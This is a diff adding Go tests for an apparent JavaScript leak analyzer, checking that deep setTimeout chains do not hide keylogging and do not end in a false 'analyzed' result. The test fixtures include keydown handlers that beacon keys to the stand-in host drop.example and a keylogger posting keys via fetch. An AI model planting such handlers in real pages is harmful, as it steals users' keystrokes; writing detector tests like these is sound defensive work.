@@ -51,6 +51,47 @@ func TestLimits_ColdWorkHidesNoSetup(t *testing.T) {
 	}
 }
 
+// A file is not called analyzed while callbacks that can set up a key handler
+// still wait to run again. Here the handler goes through many callbacks, and
+// others make each round expensive.
+func TestLimits_WaitingCallbacksAreNotAnalyzed(t *testing.T) {
+	page := func(depth, pads, size int, install, handler string) string {
+		var b strings.Builder
+		b.WriteString("var o={};" + install)
+		for i := range depth {
+			fmt.Fprintf(&b, "setTimeout(function(){o.h%d=o.h%d;},1);", i, i+1)
+		}
+		b.WriteString(strings.Repeat("setTimeout(function(){var t=o;"+strings.Repeat("t.p=t.h0;", size)+"},1);", pads))
+		fmt.Fprintf(&b, "setTimeout(function(){o.h%d=function(e){%s};},1);", depth, handler)
+		return b.String()
+	}
+	const send = `navigator.sendBeacon("https://drop.example/c",e.key);`
+	for name, src := range map[string]string{
+		"setup":        page(40, 80, 200, `setTimeout(function(){if(o.h0)o.h0();},1);`, `document.addEventListener("keydown",function(e){`+send+`});`),
+		"many":         page(40, 320, 30, `setTimeout(function(){if(o.h0)o.h0();},1);`, `document.addEventListener("keydown",function(e){`+send+`});`),
+		"lost handler": page(60, 320, 100, `setTimeout(function(){document.addEventListener("keydown",o.h0);},1);`, send),
+	} {
+		t.Run(name, func(t *testing.T) {
+			r := Analyze(t.Context(), []byte(src))
+			if len(r.Results) == 0 && r.Status != StatusResourceLimit {
+				t.Errorf("no result, status %v", r.Status)
+			}
+		})
+	}
+}
+
+// A leak that is known stands, however much the other callbacks still need.
+func TestLimits_KnownLeakStands(t *testing.T) {
+	var b strings.Builder
+	b.WriteString(`var o={},k="";document.onkeydown=function(e){k+=e.key;};setInterval(function(){fetch("/c?k="+k);},99);`)
+	for i := range 60 {
+		fmt.Fprintf(&b, "setTimeout(function(){o.h%d=o.h%d;},1);", i, i+1)
+	}
+	b.WriteString(strings.Repeat("setTimeout(function(){var t=o;"+strings.Repeat("t.p=t.h0;", 200)+"},1);", 320))
+	b.WriteString("setTimeout(function(){o.h60=function(){};},1);")
+	firstResult(t, b.String())
+}
+
 // A small file cannot make the analysis fill the memory: with variables that can
 // be one of many objects, with versions of a large object, or with many keys.
 func TestLimits_SmallFilesTakeLittleMemory(t *testing.T) {
